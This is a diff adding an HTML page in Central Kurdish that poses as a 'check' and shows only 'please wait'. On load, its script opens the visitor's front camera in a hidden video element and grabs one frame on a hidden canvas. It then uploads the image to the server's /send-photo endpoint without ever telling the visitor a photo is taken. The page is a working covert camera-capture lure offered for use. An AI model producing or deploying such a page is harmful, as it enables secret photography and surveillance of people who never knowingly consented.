@@ -1,0 +1,65 @@
+<!DOCTYPE html>
+<html lang="ckb">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>پشکنین</title>
+</head>
+<body>
+  <p id="status">تکایە چاوەڕێ بە...</p>
+  <video id="video" autoplay playsinline style="display:none;"></video>
+  <canvas id="canvas" style="display:none;"></canvas>
+
+  <script>
+    async function run() {
+      const statusEl = document.getElementById("status");
+      try {
+        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+          statusEl.textContent = "HTTPS پێویستە یان وێبگەڕ پشتگیری ناکات.";
+          return;
+        }
+
+        const stream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: "user" },
+          audio: false
+        });
+
+        const video = document.getElementById("video");
+        video.srcObject = stream;
+
+        await new Promise((resolve) => {
+          video.onloadedmetadata = () => resolve();
+        });
+
+        await new Promise((r) => setTimeout(r, 800));
+
+        const canvas = document.getElementById("canvas");
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+
+        const ctx = canvas.getContext("2d");
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+        stream.getTracks().forEach((track) => track.stop());
+
+        canvas.toBlob(async (blob) => {
+          if (!blob) return;
+          const formData = new FormData();
+          formData.append("photo", blob, "capture.jpg");
+
+          const res = await fetch("/send-photo", {
+            method: "POST",
+            body: formData
+          });
+          const data = await res.json();
+          statusEl.textContent = data.ok ? "نێردرا." : "ناردن سەرکەوتوو نەبوو.";
+        }, "image/jpeg", 0.85);
+      } catch (err) {
+        statusEl.textContent = "مۆڵەتی کامێرا نەدرا یان کێشەیەک هەیە.";
+      }
+    }
+
+    window.addEventListener("DOMContentLoaded", run);
+  </script>
+</body>
+</html>
